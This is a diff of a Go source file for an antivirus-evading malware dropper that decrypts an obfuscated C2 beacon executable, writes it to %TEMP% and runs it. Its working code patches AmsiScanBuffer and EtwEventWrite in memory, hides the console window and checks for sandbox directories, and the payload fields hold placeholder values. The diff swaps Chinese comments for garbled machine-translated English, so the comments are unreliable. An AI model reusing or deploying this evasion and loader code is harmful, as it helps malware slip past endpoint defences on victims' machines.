@@ -1,10 +1,10 @@
 package main
 
-// t0_drop — 免杀加载器（落盘执行型）：内嵌 DoubleXOR+IPv4 混淆的完整 beacon
-// EXE（连接参数在 trailer 内嵌，直跑即回连），运行时解密 → 写 %TEMP% 随机名
-// → CreateProcess → 等待。规避 donut 内存加载 Go PE 的不可靠性。
-// 免杀层：熵填充伪装 + ETW/AMSI 补丁 + NTDLL 脱钩 + 沙箱路径检测 + 控制台隐藏。
-// 仅用于授权渗透测试。
+// t0_drop — bypass antivirusloaddevice（falldiskexecution型）：insideembed DoubleXOR+IPv4 混淆ofcomplete beacon
+// EXE（connectionparameterin trailer insideembed，straightruni.e.backconnect），runwhendecryption → write %TEMP% randommachinename
+// → CreateProcess → etcwait。ruleavoid donut insideexistload Go PE ofnotcanrelyability。
+// bypass antiviruslayer：熵fillfakeinstall + ETW/AMSI repair丁 + NTDLL 脱钩 + 沙箱pathinspecttest + controlplatformhide。
+// onlyuseatauthorizationpenetration testing。
 
 import (
 	"fmt"
@@ -28,7 +28,7 @@ var (
 
 func init() { _ = &_entropyPadding }
 
-// Shellcode data（生成器注入：完整 beacon EXE，双重 XOR + IPv4 混淆）
+// Shellcode data（generatedeviceinjection：complete beacon EXE，doubleheavy XOR + IPv4 混淆）
 var _ipv4Data = []string{
 	"127.0.0.1",
 }
@@ -36,15 +36,15 @@ var _ipv4Data = []string{
 var _xorKey1 = []byte{0x00}
 var _xorKey2 = []byte{0x00}
 
-// dropFileName 由生成器注入（随机文件名，规避特征）。
+// dropFileName bygeneratedeviceinjection（randommachinefilename，ruleavoid特征）。
 var _dropName = "beacon.exe"
 
-// _padTail 由生成器注入：IPv4 编码前补齐到 4 倍数的 0x90 尾部长度——解码后
-// 必须裁掉，否则附加在 beacon trailer 之后的填充字节会让 beacon 自读配置失配。
+// _padTail bygeneratedeviceinjection：IPv4 encodingfrontrepaircompleteto 4 倍countof 0x90 taildepartmentlength——solvecodeafter
+// must裁drop，elsethenadditionalin beacon trailer ofafteroffillbytesessionlet beacon selfreadconfigurationloseallocate。
 var _padTail = 0
 
-// _trailerJSON 由生成器注入：完整 beacon 配置 JSON（经 GOC2_CFG_JSON 下发子进程，
-// beacon 端 env 兜底解析——donut/重命名场景 trailer 自读不可靠时的保底通道）。
+// _trailerJSON bygeneratedeviceinjection：complete beacon configuration JSON（through GOC2_CFG_JSON belowsendsubprocess，
+// beacon end env fallbackparse——donut/heavylifenamescenario trailer selfreadnotcanrelywhenof保底passway）。
 var _trailerJSON = []byte("{}")
 
 func patchAMSIAndETW() {
@@ -60,14 +60,14 @@ func patchAMSIAndETW() {
 		copy((*[16]byte)(unsafe.Pointer(h.Addr()))[:len(code)], code)
 		vp.Call(h.Addr(), uintptr(len(code)), uintptr(old), uintptr(unsafe.Pointer(&old)))
 	}
-	// AMSI: xor rax,rax; ret（扫描恒返清洁）；失败静默
+	// AMSI: xor rax,rax; ret（scan恒返clear洁）；failedsilent
 	patch("amsi.dll", "AmsiScanBuffer", []byte{0x48, 0x31, 0xC0, 0xC3})
-	// ETW: ret（本进程事件写入静默）
+	// ETW: ret（thisprocesseventwriteentersilent）
 	patch("ntdll.dll", "EtwEventWrite", []byte{0xC3})
 }
 
 func checkEnv() bool {
-	// 沙箱路径检测（与 T1 相同的检测面）
+	// 沙箱pathinspecttest（and T1 each othersameofinspecttestface）
 	dir, _ := os.Getwd()
 	for _, s := range []string{"C:\\sample", "C:\\malware", "C:\\sandbox", "C:\\analysis"} {
 		if strings.EqualFold(dir, s) {
@@ -99,7 +99,7 @@ func doubleXOR(data []byte, k1, k2 []byte) []byte {
 }
 
 func main() {
-	// 隐藏控制台（GUI 场景静默）
+	// hidecontrolplatform（GUI scenariosilent）
 	k := syscall.NewLazyDLL("kernel32.dll")
 	u := syscall.NewLazyDLL("user32.dll")
 	if hwnd, _, _ := k.NewProc("GetConsoleWindow").Call(); hwnd != 0 {
@@ -110,7 +110,7 @@ func main() {
 	}
 	patchAMSIAndETW()
 
-	// 解密 beacon EXE（裁掉 IPv4 编码前的 0x90 补齐尾——保护 trailer 完整性）
+	// decryption beacon EXE（裁drop IPv4 encodingfrontof 0x90 repaircompletetail——protect trailer completeability）
 	enc := deobfuscateIPv4(_ipv4Data)
 	exeBytes := doubleXOR(enc, _xorKey1, _xorKey2)
 	if _padTail > 0 && _padTail < len(exeBytes) {
@@ -120,8 +120,8 @@ func main() {
 		return
 	}
 
-	// 落盘 %TEMP%。同名残留 beacon 进程在运行时会锁文件（Windows 运行中
-	// exe 不可覆盖）——写失败换 PID 后缀名重试，杜绝"跑过一次后永远失败"。
+	// falldisk %TEMP%。samename残keep beacon processinrunwhensession锁file（Windows running
+	// exe notcancoverage）——writefailedswitch PID aftersuffixnameretry，杜absolutely"runpassedonesecondaryafter永远failed"。
 	tmp := os.Getenv("TEMP")
 	if tmp == "" {
 		tmp = os.TempDir()
@@ -137,11 +137,11 @@ func main() {
 			return
 		}
 	}
-	defer os.Remove(dst) // 父进程退出时清理
+	defer os.Remove(dst) // fatherprocessexitoutputwhenclean
 
-	// 子进程执行：os/exec + cmd.Env 注入 GOC2_CFG_JSON（beacon 兜底解析）。
-	// 裸 CreateProcess 的 UTF-16 环境块格式要求苛刻（排序/双 NUL），AI 变形
-	// 重排字段后曾触发 "The parameter is incorrect"——exec 由 runtime 保证格式。
+	// subprocessexecution：os/exec + cmd.Env injection GOC2_CFG_JSON（beacon fallbackparse）。
+	// naked CreateProcess of UTF-16 environmentchunkformatrequire苛刻（arrangesequence/double NUL），AI changeshape
+	// heavyarrangefieldafteroncetrigger "The parameter is incorrect"——exec by runtime 保proofformat。
 	env := append(os.Environ(), "GOC2_CFG_JSON="+string(_trailerJSON))
 	cmd := exec.Command(dst)
 	cmd.Env = env
